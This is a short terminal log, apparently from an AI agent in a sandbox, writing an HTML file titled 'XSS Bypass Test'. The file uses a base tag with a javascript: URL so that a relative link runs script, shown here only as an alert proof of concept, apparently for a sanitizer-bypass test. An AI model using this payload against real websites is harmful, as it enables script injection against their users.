@@ -1,0 +1,16 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+>     <base href="javascript:alert('XSS Bypass Successful!')//">
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <a href="#">Test Link</a>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
